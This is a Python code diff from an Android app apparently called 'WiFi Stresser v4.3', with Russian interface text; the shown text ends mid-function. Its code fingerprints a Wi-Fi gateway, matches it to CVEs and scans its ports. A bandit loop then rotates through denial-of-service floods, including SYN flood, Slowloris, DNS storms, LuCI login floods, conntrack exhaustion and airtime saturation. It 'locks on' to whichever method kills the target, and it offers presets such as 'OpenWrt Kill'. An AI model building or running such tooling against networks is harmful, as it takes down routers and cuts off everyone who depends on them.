+    def _ui_and_timer_loop(self):
+        last_total = 0
+        last_time = time.time()
+        timer_accumulator = 0.0
+        while self.running and not self.stop_flag:
+            time.sleep(0.4)
+            now = time.time()
+            dt = now - last_time
+            last_time = now
+            with self.stats_lock:
+                current_total = sum(v for k, v in self.stats.items() if k != "errors")
+            if dt > 0:
+                self.pps = int((current_total - last_total) / dt)
+                if self.pps > self.peak_pps:
+                    self.peak_pps = self.pps
+                last_total = current_total
+            if self.duration > 0:
+                timer_accumulator += dt
+                if timer_accumulator >= 1.0:
+                    dec = int(timer_accumulator)
+                    self.time_left = max(0, self.time_left - dec)
+                    timer_accumulator -= dec
+                    if self.time_left <= 0:
+                        threading.Thread(target=self._stop_stress, daemon=True).start()
+                        break
+            self.refresh()
+
+    def _vitality_monitor_loop(self):
+        time.sleep(2.0)
+        while self.running and not self.stop_flag:
+            self._probe_service()
+            time.sleep(1.5)
+            self._probe_service()
+            # статус живучести для UI
+            with self.win_lock:
+                fail = self.win_fail
+                total = self.win_total
+            if total > 0 and fail == total:
+                self.vitality_status = "🔴 В коме (100% потерь)"
+                self._log(f"Живучесть: {self.vitality_status}", "ERR")
+            elif self.last_latency_ms < 35:
+                self.vitality_status = f"🟢 Отличная ({self.last_latency_ms:.0f} ms)"
+            elif self.last_latency_ms < 150:
+                self.vitality_status = f"🟡 Проседает ({self.last_latency_ms:.0f} ms)"
+            elif self.last_latency_ms < 600:
+                self.vitality_status = f"🟠 Перегружен ({self.last_latency_ms:.0f} ms)"
+            else:
+                self.vitality_status = f"🔴 На грани ({self.last_latency_ms:.0f} ms)"
+            self.refresh()
+            time.sleep(1.0)
+
+    def _run_fingerprint(self):
+        if self._is_fingerprinting:
+            return
+        self._is_fingerprinting = True
+        self.fingerprint_data = {}
+        self.cve_matches = {"vendor": None, "model": None, "vulnerabilities": []}
+        self.is_old_hardware = False
+        self._log(f"🔎 Fingerprinting {self.gateway}...", "FP")
+        self.toast("🔎 Разведка цели...")
+        self.refresh()
+        threading.Thread(target=self._fingerprint_worker, daemon=True).start()
+
+    def _fingerprint_worker(self):
+        host = self.gateway.strip()
+        http_probe = FingerprintEngine.probe_http(host, 80) or FingerprintEngine.probe_http(host, 8080)
+        if http_probe:
+            self.fingerprint_data["http"] = http_probe
+            server = http_probe.get('server', 'unknown')
+            self._log(f"HTTP: {server[:50]}", "FP")
+            if FingerprintEngine.detect_old_hardware(server):
+                self.is_old_hardware = True
+                self._log(f"👴 СТАРОЕ ЖЕЛЕЗО: {server}", "OLD")
+                self.toast("👴 Старое железо обнаружено!")
+        https_probe = FingerprintEngine.probe_http(host, 443)
+        if https_probe and https_probe.get("server"):
+            self.fingerprint_data["https"] = https_probe
+        ssh_probe = FingerprintEngine.probe_ssh(host, 22)
+        if ssh_probe:
+            self.fingerprint_data["ssh"] = ssh_probe
+            self._log(f"SSH: {ssh_probe['banner'][:60]}", "FP")
+        upnp_probe = FingerprintEngine.probe_upnp(host)
+        if upnp_probe and upnp_probe.get("server"):
+            self.fingerprint_data["upnp"] = upnp_probe
+            self._log(f"UPnP: {upnp_probe['server'][:60]}", "FP")
+        self.cve_matches = FingerprintEngine.match_cve(self.fingerprint_data)
+        if self.cve_matches.get("vendor"):
+            self._log(f"💀 Vendor: {self.cve_matches['vendor']} ({self.cve_matches['model']})", "CVE")
+            for v in self.cve_matches["vulnerabilities"][:3]:
+                self._log(f"  {v['id']} [{v['severity']}] → {v['vector']}", "CVE")
+            self.cve_vector_weights = FingerprintEngine.recommend_vectors(self.cve_matches)
+            self.toast(f"💀 {self.cve_matches['vendor']}: {len(self.cve_matches['vulnerabilities'])} CVE")
+        else:
+            self._log("Vendor не определён", "FP")
+            self.cve_vector_weights = {}
+            self.toast("🔎 Vendor не определён")
+        self._is_fingerprinting = False
+        self.refresh()
+
+    def _run_scout_phase(self):
+        if self.scout_phase:
+            return
+        self.scout_phase = True
+        self.scout_results = {}
+        self.scout_progress = 0.0
+        self._log("🎯 Smart Scout: разведка портов + baseline", "SCOUT")
+        self.refresh()
+        threading.Thread(target=self._scout_worker, daemon=True).start()
+
+    def _scout_worker(self):
+        target_host = self.gateway.strip()
+        total = len(SCOUT_PORTS)
+        results = {}
+        for idx, port in enumerate(SCOUT_PORTS):
+            if not self.scout_phase:
+                break
+            successes = 0
+            latencies = []
+            for _ in range(5):
+                try:
+                    t0 = time.time()
+                    s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+                    s.settimeout(0.6)
+                    s.connect((target_host, port))
+                    s.close()
+                    successes += 1
+                    latencies.append((time.time() - t0) * 1000)
+                except Exception:
+                    pass
+                time.sleep(0.05)
+            success_rate = successes / 5.0
+            avg_latency = sum(latencies) / len(latencies) if latencies else 600.0
+            results[port] = {"success_rate": success_rate, "avg_latency": avg_latency,
+                             "min_latency": min(latencies) if latencies else 600.0}
+            if successes > 0:
+                self.baseline_svc[port] = max(avg_latency, 3.0)
+            self.scout_progress = (idx + 1) / total
+            self.refresh()
+        # baseline DNS
+        dns_lats = []
+        for _ in range(5):
+            try:
+                t0 = time.time()
+                d = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+                d.settimeout(0.8)
+                d.sendto(build_random_dns_query(), (target_host, 53))
+                d.recv(512)
+                d.close()
+                dns_lats.append((time.time() - t0) * 1000)
+            except Exception:
+                pass
+        if dns_lats:
+            self.baseline_dns = max(sum(dns_lats) / len(dns_lats), 3.0)
+        self.scout_results = results
+        self.scout_phase = False
+        self._log(f"🎯 Baseline: svc={self.baseline_svc} dns={self.baseline_dns:.0f}ms", "SCOUT")
+        self._init_bandit_from_scout()
+        self.refresh()
+
+    def _init_bandit_from_scout(self):
+        arms = []
+        port_method_map = {
+            80: ["HTTP", "CONNECT", "Hold", "Slowloris", "5G API Flood", "LuCI Login Flood"],
+            443: ["HTTP", "CONNECT", "QUIC", "TLS Handshake"],
+            8080: ["HTTP", "CONNECT", "Hold"],
+            8443: ["HTTP", "CONNECT", "TLS Handshake"],
+            5000: ["HTTP", "UPnP XML"],
+            53: ["UDP", "DNS Flood", "DNS Recursive Storm"],
+            1900: ["UPnP XML", "SSDP", "UPnP SOAP Flood"],
+            5351: ["UDP", "UPnP XML"],
+            5353: ["mDNS", "UDP"],
+            9090: ["HTTP", "CONNECT"]
+        }
+        if self.is_old_hardware:
+            port_method_map[80].append("Hold Aggressive")
+            self._log("👴 Добавлен Hold Aggressive для старого железа", "OLD")
+        for port, methods in port_method_map.items():
+            if port in self.scout_results and self.scout_results[port]["success_rate"] >= 0.4:
+                for method in methods:
+                    arms.append((port, method))
+        # портонезависимые убийцы
+        arms.append((-1, "Conntrack Exhaustion"))
+        arms.append((-1, "Airtime Saturator"))
+        if not arms:
+            arms = [(80, "HTTP"), (53, "DNS Flood"), (-1, "Conntrack Exhaustion")]
+        self.bandit = UCB1Bandit(arms, cve_weights=self.cve_vector_weights)
+        self.arm_order = list(arms)
+        self.rr_index = 0
+        self.first_pass_done = False
+        self.locked_arm = None
+        self._log(f"🧠 Bandit: {len(arms)} рук", "ML")
+        method_vector_map = {
+            "HTTP": "http_fuzz", "UPnP XML": "upnp_soap", "SSDP": "ssdp", "DNS Flood": "dns_fuzz",
+            "Hold Aggressive": "http_fuzz", "UPnP SOAP Flood": "upnp_soap",
+            "DNS NXDOMAIN Flood": "dns_fuzz", "5G API Flood": "api_flood",
+            "DNS Recursive Storm": "dns_recursive", "LuCI Login Flood": "luci_flood"
+        }
+        best_arm = None
+        best_score = -1.0
+        for arm in arms:
+            port, method = arm
+            info = self.scout_results.get(port, {})
+            lat = info.get("avg_latency", 600.0)
+            norm_lat = min(lat / 500.0, 1.0)
+            score = info.get("success_rate", 0) * (1.0 - norm_lat)
+            vec = method_vector_map.get(method)
+            if vec and vec in self.cve_vector_weights and self.cve_vector_weights[vec] > 0:
+                score += self.cve_vector_weights[vec] * 0.5
+                self._log(f"💀 CVE boost for {method}", "CVE")
+            if method in ("Conntrack Exhaustion", "Airtime Saturator", "TLS Handshake", "LuCI Login Flood"):
+                score += 0.15
+            if score > best_score:
+                best_score = score
+                best_arm = arm
+        if best_arm:
+            self.current_arm = best_arm
+            if best_arm[0] > 0:
+                self.port = best_arm[0]
+            self.method = best_arm[1]
+            self.set_setting("method", self.method)
+            self._log(f"🎯 Старт: {self.port}/{self.method}", "ML")
+
+    def _auto_tune_threads(self):
+        old_udp = self.udp_threads
+        old_tcp = self.tcp_threads
+        if self.last_latency_ms < 60 and self.last_success_rate > 0.95:
+            self.udp_threads = min(1024, self.udp_threads + 48)
+            self.tcp_threads = min(128, self.tcp_threads + 12)
+            self._log(f"🧠 АУР: цель здорова → UDP:{self.udp_threads} TCP:{self.tcp_threads}", "ML")
+        if self._resource_errors_flag:
+            self._log("🧠 АУР: лимит ОС достигнут, держу максимум", "ML")
+            with self.error_lock:
+                self._resource_errors_flag = False
+        if self.udp_threads != old_udp:
+            self.set_setting("udp_threads", self.udp_threads)
+        if self.tcp_threads != old_tcp:
+            self.set_setting("tcp_threads", self.tcp_threads)
+        return (self.udp_threads, self.tcp_threads) != (old_udp, old_tcp)
+
+    def _bandit_decision_loop(self):
+        """АУР v4: оконная награда, dwell 18с, round-robin, lock-on-kill."""
+        self._reset_window(self.current_arm)
+        dwell_start = time.time()
+        tick = 0
+        while self.running and not self.stop_flag:
+            time.sleep(2.0)
+            if not self.running or self.stop_flag or not self.smart_ml or not self.bandit:
+                continue
+            tick += 1
+            if tick % 3 != 0:
+                continue
+            reward = self._finalize_window()
+            threads_changed = self._auto_tune_threads()
+            if threads_changed:
+                self._restart_workers_with_new_arm()
+            if reward >= 0.8 and self.win_arm:
+                if self.locked_arm != self.win_arm:
+                    self.locked_arm = self.win_arm
+                    self._log(f"🔒 LOCK: цель убивается рукой {self.win_arm[0]}/{self.win_arm[1]}, эксплуатирую", "LOCK")
+                    self.udp_threads = min(1024, int(self.udp_threads * 1.25))
+                    self.tcp_threads = min(128, int(self.tcp_threads * 1.25))
+                    self._restart_workers_with_new_arm()
+            now = time.time()
+            if now - dwell_start < 18.0:
+                self._reset_window(self.current_arm)
+                continue
+            target = None
+            if self.locked_arm:
+                if self.current_arm != self.locked_arm:
+                    target = self.locked_arm
+            elif not self.first_pass_done:
+                target = self.arm_order[self.rr_index % len(self.arm_order)]
+                self.rr_index += 1
+                if self.rr_index >= len(self.arm_order):
+                    self.first_pass_done = True
+                    self._log("🧠 Первый проход завершён, перехожу на exploit", "ML")
+            else:
+                best = self.bandit.get_best_arm()
+                bm = self.bandit.mean(best)
+                cm = self.bandit.mean(self.current_arm) if self.current_arm else 0.0
+                if best != self.current_arm and bm - cm > 0.12:
+                    target = best
+                elif random.random() < 0.08:
+                    target = random.choice(self.arm_order)
+            if target and target != self.current_arm:
+                self._switch_to_arm(target)
+            dwell_start = time.time()
+            self._reset_window(self.current_arm)
+            self.refresh()
+
+    def _switch_to_arm(self, new_arm):
+        if self.current_arm:
+            self._log(f"🔄 SWITCH: {self.current_arm[0]}/{self.current_arm[1]} → {new_arm[0]}/{new_arm[1]}", "SWITCH")
+        self.current_arm = new_arm
+        if new_arm[0] > 0:
+            self.port = new_arm[0]
+            self.set_setting("port", self.port)
+        self.method = new_arm[1]
+        self.set_setting("method", self.method)
+        self.switches_count += 1
+        self._restart_workers_with_new_arm()
+
+    def _restart_workers_with_new_arm(self):
+        if not self.running:
+            return
+        old_flag = self.stop_flag
+        self.stop_flag = True
+        time.sleep(0.3)
+        with self.sockets_lock:
+            for sock in list(self.sockets):
+                self._safe_close_socket(sock)
+            self.sockets.clear()
+        self.threads.clear()
+        self.stop_flag = old_flag
+        is_tcp = self.method in ["CONNECT", "HTTP", "Hold", "Slowloris", "SlowBody", "SYN Flood",
+                                 "Hold Aggressive", "5G API Flood", "TLS Handshake", "LuCI Login Flood"]
+        threads_to_spawn = self.tcp_threads if is_tcp else self.udp_threads
+        worker = self._method_map().get(self.method, self._udp_worker)
+        threading.Thread(target=self._spawn_workers_async, args=(worker, threads_to_spawn), daemon=True).start()
+
+    def _method_map(self):
+        return {
+            "UDP": self._udp_worker, "CONNECT": self._connect_worker,
+            "HTTP": self._http_worker, "Hold": self._hold_worker,
+            "Slowloris": self._slowloris_worker, "SlowBody": self._slowbody_worker,
+            "UPnP XML": self._upnp_worker, "DNS Flood": self._dns_worker,
+            "SYN Flood": self._syn_worker, "ICMP Flood": self._icmp_worker,
+            "mDNS": self._mdns_worker, "SSDP": self._ssdp_worker,
+            "QUIC": self._quic_worker, "L2 (Root)": self._l2_worker,
+            "Hold Aggressive": self._hold_aggressive_worker,
+            "UPnP SOAP Flood": self._upnp_soap_flood_worker,
+            "DNS NXDOMAIN Flood": self._dns_nxdomain_flood_worker,
+            "5G API Flood": self._5g_api_flood_worker,
+            "DNS Recursive Storm": self._dns_recursive_storm_worker,
+            "TLS Handshake": self._tls_handshake_worker,
+            "LuCI Login Flood": self._luci_login_worker,
+            "Conntrack Exhaustion": self._conntrack_worker,
+            "Airtime Saturator": self._airtime_worker
+        }
+
+    def _start_benchmark(self):
+        if self.benchmark_running or not self.benchmark_routers:
+            return
+        self.benchmark_running = True
+        self.benchmark_results = {}
+        self._log(f"📊 Benchmark: {len(self.benchmark_routers)} роутеров", "BENCH")
+        threading.Thread(target=self._benchmark_worker, daemon=True).start()
+
+    def _benchmark_worker(self):
+        for router in self.benchmark_routers:
+            if not self.benchmark_running:
+                break
+            name = router.get("name", "unknown")
+            ip = router.get("ip", "")
+            results = {"name": name, "ip": ip, "success_rate": 0, "avg_latency": 0, "alive": False}
+            successes = 0
+            latencies = []
+            for _ in range(10):
+                try:
+                    t0 = time.time()
+                    s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+                    s.settimeout(1.0)
+                    s.connect((ip, 80))
+                    s.close()
+                    successes += 1
+                    latencies.append((time.time() - t0) * 1000)
+                except Exception:
+                    pass
+                time.sleep(0.1)
+            results["alive"] = successes > 0
+            results["success_rate"] = successes / 10
+            if latencies:
+                results["avg_latency"] = sum(latencies) / len(latencies)
+            self.benchmark_results[ip] = results
+            self.refresh()
+        self.benchmark_running = False
+        self.refresh()
+
+    def _add_benchmark_router(self, name, ip):
+        if not name or not ip:
+            return
+        self.benchmark_routers.append({"name": name, "ip": ip})
+        self._save_benchmark_routers()
+        self.refresh()
+
+    def _remove_benchmark_router(self, ip):
+        self.benchmark_routers = [r for r in self.benchmark_routers if r.get("ip") != ip]
+        self._save_benchmark_routers()
+        self.refresh()
+
+    def _run_port_scan(self):
+        if self._is_scanning_ports:
+            return
+        self._is_scanning_ports = True
+        self.scan_results = []
+        self._log(f"Scan {self.gateway}...", "SCAN")
+        self.toast("🔍 Сканирование...")
+        self.refresh()
+        threading.Thread(target=self._async_port_scan_worker, daemon=True).start()
+
+    def _async_port_scan_worker(self):
+        target_host = self.gateway.strip()
+        open_ports = []
+        for p, name in COMMON_AUDIT_PORTS:
+            try:
+                s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+                s.settimeout(0.6)
+                res = s.connect_ex((target_host, p))
+                self._safe_close_socket(s)
+                if res == 0:
+                    open_ports.append((p, name))
+            except Exception:
+                pass
+        self._is_scanning_ports = False
+        self.scan_results = open_ports
+        if open_ports:
+            ports_str = ", ".join([f"{p} ({name})" for p, name in open_ports])
+            self._log(f"Открытые: {ports_str}", "OK")
+            self.toast(f"✅ {len(open_ports)} портов")
+        else:
+            self._log("Открытых портов нет", "WARN")
+            self.toast("⚠️ Портов не найдено")
+        self.refresh()
+
+    def _apply_preset(self, preset_name):
+        custom_preset = next((p for p in self.custom_presets if p["name"] == preset_name), None)
+        self.active_preset = preset_name
+        self.set_setting("active_preset", preset_name)
+        if custom_preset:
+            self.method = custom_preset.get("method", "UDP")
+            self.udp_threads = custom_preset.get("udp_threads", 256)
+            self.tcp_threads = custom_preset.get("tcp_threads", 32)
+            self.bypass_mode = custom_preset.get("bypass_mode", False)
+            self.port = custom_preset.get("port", 80)
+            self.toast(f"🎯 {preset_name}")
+        elif preset_name == "Standart":
+            self.method = "HTTP"
+            self.tcp_threads = 64
+            self.bypass_mode = False
+            self.port = 80
+            self.toast("🎯 Стандартный (HTTP)")
+        elif preset_name == "Keenetic":
+            self.method = "Mixed"
+            self.udp_threads = 128
+            self.tcp_threads = 24
+            self.bypass_mode = True
+            self.port = 53
+            self.toast("🛡️ Keenetic (Bypass 4.0)")
+        elif preset_name == "Radio":
+            self.method = "Airtime Saturator"
+            self.udp_threads = 512
+            self.bypass_mode = True
+            self.toast("📡 Радиоэфир (Airtime)")
+        elif preset_name == "MaxStress":
+            self.method = "Mixed"
+            self.udp_threads = 512
+            self.tcp_threads = 64
+            self.bypass_mode = True
+            self.toast("🔥 Max Stress")
+        elif preset_name == "OldHardware":
+            self.method = "Hold Aggressive"
+            self.tcp_threads = 48
+            self.bypass_mode = False
+            self.port = 80
+            self.toast("👴 Старое железо (Hold Aggressive)")
+        elif preset_name == "5G Router":
+            self.method = "5G API Flood"
+            self.tcp_threads = 96
+            self.bypass_mode = False
+            self.port = 80
+            self.toast("📡 5G роутер (API Flood)")
+        elif preset_name == "OpenWrt Kill":
+            self.method = "LuCI Login Flood"
+            self.tcp_threads = 96
+            self.bypass_mode = False
+            self.port = 80
+            self.toast("💀 OpenWrt (LuCI crypt burn)")
+        self.set_setting("method", self.method)
+        self.set_setting("udp_threads", self.udp_threads)
+        self.set_setting("tcp_threads", self.tcp_threads)
+        self.set_setting("bypass_mode", self.bypass_mode)
+        self.set_setting("port", self.port)
+        self.refresh()
+
+    def _export_audit_report(self):
+        with self.stats_lock:
+            total_packets = sum(v for k, v in self.stats.items() if k != "errors")
+            stats_copy = dict(self.stats)
+        dur_text = f"{self.duration} сек" if self.duration > 0 else "Без лимита"
+        report_lines = [
+            "📋 === ОТЧЁТ АУДИТА (WiFi Stresser v4.3) ===",
+            f"👤 Автор: {__author__}",
+            f"🎯 Цель: {self.gateway}:{self.port}",
+            f"⚡ Метод: {self.method} (Пресет: {self.active_preset})",
+            f"🧵 Потоки: UDP:{self.udp_threads} TCP:{self.tcp_threads} | Длительность: {dur_text}",
+            f"🛡️ Bypass: {'ON' if self.bypass_mode else 'OFF'}",
+            f"🧠 АУР: {'ON' if self.smart_ml else 'OFF'} | Switches: {self.switches_count} | Lock: {self.locked_arm[1] if self.locked_arm else 'нет'}",
+            f"👴 Старое железо: {'Да' if self.is_old_hardware else 'Нет'}",
+            f"💥 Fuzzing: {'ON' if self.enable_fuzzing else 'OFF'}",
+            f"🩺 Живучесть: {self.vitality_status}",
+            f"📊 Всего: {total_packets:,} пак".replace(",", " "),
+            f"📈 ПИК: ~{self.peak_pps} пак/сек",
+            "--- Векторы ---",
+            f"• UDP: {stats_copy.get('udp', 0)}",
+            f"• UPnP: {stats_copy.get('upnp', 0)}",
+            f"• DNS: {stats_copy.get('dns', 0)}",
+            f"• HTTP: {stats_copy.get('http', 0)}",
+            f"• TCP Connect: {stats_copy.get('connect', 0)}",
+            f"• Hold/Slow: {stats_copy.get('hold', 0)}",
+            f"• SYN: {stats_copy.get('syn', 0)}",
+            f"• mDNS: {stats_copy.get('mdns', 0)}",
+            f"• SSDP: {stats_copy.get('ssdp', 0)}",
+            f"• QUIC: {stats_copy.get('quic', 0)}",
+            f"• 5G API: {stats_copy.get('api', 0)}",
+            f"• TLS HS: {stats_copy.get('tls', 0)}",
+            f"• LuCI: {stats_copy.get('luci', 0)}",
+            f"• Conntrack: {stats_copy.get('ct', 0)}",
+            f"• Airtime: {stats_copy.get('air', 0)}",
+            f"• FUZZ: {stats_copy.get('fuzz', 0)}",
+            f"• L2: {stats_copy.get('l2', 0)}",
+            f"• ERRORS: {stats_copy.get('errors', 0)}"
+        ]
+        if self.cve_matches.get("vendor"):
+            report_lines.append("--- 💀 Fingerprint + CVE ---")
+            report_lines.append(f"Vendor: {self.cve_matches['vendor']} ({self.cve_matches['model']})")
+            for v in self.cve_matches["vulnerabilities"][:5]:
+                report_lines.append(f"  {v['id']} [{v['severity']}] {v['desc']}")
+        if self.bandit:
+            report_lines.append("--- 🧠 АУР Bandit (оконные reward) ---")
+            for stat in self.bandit.get_arm_stats()[:12]:
+                port, method = stat["arm"]
+                report_lines.append(f"  {port}/{method}: reward={stat['avg_reward']:.3f} pulls={stat['pulls']}")
+        report_lines.append("=" * 50)
+        self.generated_report_text = "\n".join(report_lines)
+        try:
+            timestamp_str = time.strftime("%Y%m%d_%H%M%S")
+            export_data = {
+                "version": "4.3", "gateway": self.gateway, "port": self.port,
+                "method": self.method, "total_packets": total_packets, "peak_pps": self.peak_pps,
+                "stats": stats_copy, "vitality": self.vitality_status,
+                "cve": self.cve_matches, "switches": self.switches_count,
+                "locked_arm": list(self.locked_arm) if self.locked_arm else None
+            }
+            json_path = f"/sdcard/Download/wifi_audit_{timestamp_str}.json"
+            with open(json_path, "w", encoding="utf-8") as f:
+                json.dump(export_data, f, ensure_ascii=False, indent=4)
+            csv_path = f"/sdcard/Download/wifi_audit_{timestamp_str}.csv"
+            with open(csv_path, "w", newline="", encoding="utf-8") as f:
+                writer = csv.writer(f)
+                writer.writerow(["Metric", "Value"])
+                for k, v in export_data.items():
+                    if isinstance(v, dict):
+                        for sub_k, sub_v in v.items():
+                            writer.writerow([f"{k}_{sub_k}", sub_v])
+                    else:
+                        writer.writerow([k, v])
+            self._log("Сохранено в Download", "OK")
+        except Exception as e:
+            self._log(f"Ошибка: {e}", "ERR")
+        copied = False
+        try:
+            from com.chaquo.python import Python
+            from android.content import Context, ClipData
+            app_context = Python.getPlatform().getApplication()
+            clipboard = app_context.getSystemService(Context.CLIPBOARD_SERVICE)
+            clip = ClipData.newPlainText("WiFi Stresser Report", self.generated_report_text)
+            clipboard.setPrimaryClip(clip)
+            copied = True
+        except Exception:
+            pass
+        self.toast("📋 Отчёт скопирован!" if copied else "📄 Отчёт готов")
+        self.navigate("report")
+
+    def _open_rickroll(self):
+        url = "https://www.youtube.com/watch?v=dQw4w9WgXcQ"
+        try:
+            from com.chaquo.python import Python
+            from android.content import Intent
+            from android.net import Uri
+            activity = Python.getPlatform().getApplication()
+            intent = Intent(Intent.ACTION_VIEW, Uri.parse(url))
+            intent.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK)
+            activity.startActivity(intent)
+        except Exception:
+            self.toast("⚡ Роутер уничтожен (в параллельной вселенной)")
+
+    def _get_wifi_info(self):
+        ssid = None
+        ip = None
+        is_wifi = False
+        try:
+            device_info = self.api.getDevice()
+            if device_info:
+                data = json.loads(device_info) if isinstance(device_info, str) else device_info
+                wifi = data.get("wifi", {}) or data.get("network", {}).get("wifi", {})
+                raw_ssid = wifi.get("ssid") or wifi.get("name") or wifi.get("SSID")
+                raw_ip = wifi.get("ip") or wifi.get("IP") or wifi.get("address")
+                if raw_ssid and str(raw_ssid).strip() not in ["<unknown ssid>", "0x", "", "null", "None"]:
+                    ssid = str(raw_ssid).strip()
+                    is_wifi = True
+                if raw_ip and str(raw_ip).strip() not in ["", "null", "None"]:
+                    ip = str(raw_ip).strip()
+        except Exception:
+            pass
+        if not ip or ip in ["—", "127.0.0.1"]:
+            try:
+                s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+                s.settimeout(0.4)
+                s.connect(("8.8.8.8", 80))
+                ip = s.getsockname()[0]
+                self._safe_close_socket(s)
+            except Exception:
+                ip = None
+        if ip:
+            if ip.startswith("198.18."):
+                ssid = "VPN Fake-IP"
+                is_wifi = False
+            elif ip.startswith("192.168."):
+                is_wifi = True
+                if not ssid:
+                    ssid = "Wi-Fi (LAN)"
+            else:
+                if not ssid:
+                    ssid = "Подключено"
+                    is_wifi = True
+        else:
+            ssid = "Wi-Fi не подключён"
+        return ssid, ip or "—", is_wifi
+
+    def _init_auto_gateway(self):
+        _, ip, is_wifi = self._get_wifi_info()
+        if is_wifi and ip and ip != "—" and "." in ip:
+            octets = ip.split(".")
+            octets[-1] = "1"
+            self.gateway = ".".join(octets)
+            self.set_setting("gateway", self.gateway)
+        else:
+            if not self.gateway or self.gateway.startswith("198.18."):
+                self.gateway = "192.168.1.1"
+
+    def _auto_detect_gateway(self):
+        _, ip, _ = self._get_wifi_info()
+        if ip and ip != "—" and "." in ip:
+            if ip.startswith("198.18."):
+                self.toast("⚠️ Отключите VPN")
+                return
+            octets = ip.split(".")
+            if len(octets) == 4:
+                octets[-1] = "1"
+                self.gateway = ".".join(octets)
+                self.set_setting("gateway", self.gateway)
+                self.toast(f"🎯 Шлюз: {self.gateway}")
+                self.refresh()
+                return
+        self.toast("❌ Не удалось")
+
+    def _test_gateway_reachability(self):
+        if self._is_pinging:
+            return
+        self._is_pinging = True
+        self.ping_status = "⏳ Проверка..."
+        self.refresh()
+        threading.Thread(target=self._async_ping_worker, daemon=True).start()
+
+    def _async_ping_worker(self):
+        target_host = self.gateway.strip()
+        target_port = self.port
+        try:
+            t0 = time.time()
+            s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+            s.settimeout(1.2)
+            s.connect((target_host, target_port))
+            self._safe_close_socket(s)
+            ms = round((time.time() - t0) * 1000, 1)
+            self.ping_status = f"✅ {ms} ms (порт {target_port})"
+            self._log(self.ping_status, "OK")
+        except Exception as e:
+            self.ping_status = f"❌ {target_host}:{target_port} недоступен"
+            self._log(f"Недоступен: {e}", "ERR")
+        finally:
+            self._is_pinging = False
+            self.refresh()
+
+    def _get_mixed_tcp_methods(self):
+        methods = []
+        if self.mixed_connect: methods.append(self._connect_once)
+        if self.mixed_http: methods.append(self._http_once)
+        if self.mixed_hold: methods.append(self._hold_once)
+        if self.mixed_slowloris: methods.append(self._slowloris_once)
+        if self.mixed_slowbody: methods.append(self._slowbody_once)
+        if self.mixed_syn: methods.append(self._syn_once)
+        if self.mixed_api: methods.append(self._5g_api_once)
+        if self.mixed_tls: methods.append(self._tls_once)
+        if self.mixed_luci: methods.append(self._luci_once)
+        return methods
+
+    def _get_mixed_udp_methods(self):
+        methods = []
+        if self.mixed_udp: methods.append(self._udp_once)
+        if self.mixed_upnp: methods.append(self._upnp_once)
+        if self.mixed_dns: methods.append(self._dns_once)
+        if self.mixed_mdns: methods.append(self._mdns_once)
+        if self.mixed_ssdp: methods.append(self._ssdp_once)
+        if self.mixed_quic: methods.append(self._quic_once)
+        if self.mixed_ct: methods.append(self._ct_once)
+        if self.mixed_air: methods.append(self._air_once)
+        if self.mixed_icmp and (self.has_root or self.has_shizuku):
+            methods.append(self._icmp_once)
+        if self.mixed_l2 and (self.has_root or self.has_shizuku):
+            methods.append(self._l2_once)
+        return methods
+
+    def on_setting_changed(self, payload):
+        key = payload.get("key")
+        value = payload.get("value")
+        if key == "udp_threads":
+            self.udp_threads = int(value)
+        elif key == "tcp_threads":
+            self.tcp_threads = int(value)
+        elif key == "throttle_ignore":
+            self.throttle_ignore = bool(value)
+        self.refresh()
+
+    def _method_chip(self, ui, method, available):
+        return ui.chip(
+            method,
+            selected=(self.method == method),
+            on_click=lambda: self._set_method(method) if available else None
+        )
+
+    def _duration_chip(self, ui, duration_val, label):
+        return ui.chip(
+            label,
+            selected=(self.duration == duration_val),
+            on_click=lambda: self._set_duration(duration_val)
+        )
+
+    def screen_main(self, ui, api, state):
+        ssid, ip, is_wifi = self._get_wifi_info()
+        is_shizuku = self.has_shizuku
+        is_root = self.has_root
+        l2_available = is_root or is_shizuku
+        log_content = "\n".join(self.logs[-7:]) if self.logs else "Событий нет."
+
+        fp_lines = []
+        if self._is_fingerprinting:
+            fp_lines.append(ui.text("🔎 Fingerprinting...", "bodySmall"))
+        elif self.cve_matches.get("vendor"):
+            fp_lines.append(ui.text(f"🔎 Vendor: {self.cve_matches['vendor']} ({self.cve_matches['model']})", "bodySmall"))
+            fp_lines.append(ui.text(f"💀 CVE: {len(self.cve_matches['vulnerabilities'])}", "bodySmall"))
+
+        mode_cards = [
+            ui.text("Режим стресс-теста", "titleMedium"),
+            ui.row([
+                self._method_chip(ui, "UDP", True),
+                self._method_chip(ui, "CONNECT", True),
+                self._method_chip(ui, "HTTP", True),
+            ], spacing=6, fill_max_width=True),
+            ui.row([
+                self._method_chip(ui, "Hold", True),
+                self._method_chip(ui, "Slowloris", True),
+                self._method_chip(ui, "SlowBody", True),
+            ], spacing=6, fill_max_width=True),
+            ui.row([
+                self._method_chip(ui, "UPnP XML", True),
+                self._method_chip(ui, "DNS Flood", True),
+                self._method_chip(ui, "Mixed", True),
+            ], spacing=6, fill_max_width=True),
+            ui.row([
+                self._method_chip(ui, "SYN Flood", True),
+                self._method_chip(ui, "mDNS", True),
+                self._method_chip(ui, "SSDP", True),
+            ], spacing=6, fill_max_width=True),
+            ui.row([
+                self._method_chip(ui, "QUIC", True),
+                self._method_chip(ui, "ICMP Flood", l2_available),
+                self._method_chip(ui, "L2 (Root)", l2_available),
+            ], spacing=6, fill_max_width=True),
+            ui.row([
+                self._method_chip(ui, "TLS Handshake", True),
+                self._method_chip(ui, "LuCI Login", True),
+            ], spacing=6, fill_max_width=True),
+            ui.row([
+                self._method_chip(ui, "Conntrack", True),
+                self._method_chip(ui, "Airtime", True),
+                self._method_chip(ui, "5G API", True),
+            ], spacing=6, fill_max_width=True)
+        ]
+
+        if self.method == "Mixed":
+            mode_cards.append(
+                ui.button(
+                    "⚙️ Настроить связку (Mixed)",
+                    on_click=self._open_mixed_settings,
+                    style="outlined",
+                    fill_max_width=True
+                )
+            )
+
+        time_progress = 0.0
+        if self.running and self.duration > 0:
+            time_progress = max(0.0, min(1.0, (self.duration - self.time_left) / float(self.duration)))
+
+        if self.running:
+            timer_text = "⏳ ∞ Бесконечно" if self.duration == 0 else f"⏳ Осталось: {self.time_left} сек"
+        else:
